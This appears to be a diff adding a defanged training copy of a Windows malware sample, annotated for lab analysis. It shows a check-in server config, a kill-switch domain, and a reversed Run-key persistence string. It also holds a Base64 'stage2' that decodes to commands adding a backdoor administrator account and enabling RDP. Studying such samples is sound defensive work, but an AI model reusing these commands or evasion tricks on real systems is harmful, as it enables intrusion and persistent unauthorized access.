@@ -1,0 +1,26 @@
+// ===== MALWARE SAMPLE (DEFANGED TRAINING COPY) =====
+// Found as winupdate.exe on hmi-ws-03. The lab turned it into text so it
+// CANNOT run. Read it like a detective; never run unknown code.
+// =====================================================
+
+var cfg = {
+  server:   "https://cdn-sonoran-sync.example/api/checkin",   // where it phones home
+  sleep:    300,                                              // seconds between check-ins
+  version:  "dd-2.4"
+};
+
+// stage 2: commands to run (encoded so antivirus won't spot them)
+var stage2 = "bmV0IHVzZXIgc3ZjX21haW50IFBAc3N3MHJkISAvYWRkICYgbmV0IGxvY2FsZ3JvdXAgYWRtaW5pc3RyYXRvcnMgc3ZjX21haW50IC9hZGQgJiByZWcgYWRkIEhLTE1cU1lTVEVNXFJEUCAvdiBFbmFibGVkIC9kIDE=";
+
+// safety switch: if this domain exists, the malware stops itself
+var ks = [115,116,111,112,45,100,117,115,116,45,100,101,118,105,108,46,101,120,97,109,112,108,101];
+
+// keep running after a restart (string stored backwards to hide it)
+var persist = "retadpUaliG\nuR\noisreVtnerruC\swodniW\tfosorciM\ERAWTFOS\UCKH";
+
+function main() {
+  if (domainExists(String.fromCharCode.apply(null, ks))) return;  // kill switch
+  writeRegistry(reverse(persist), "C:\\ProgramData\\winupdate.exe");
+  run(decodeBase64(stage2));
+  setInterval(checkIn, cfg.sleep * 1000);
+}
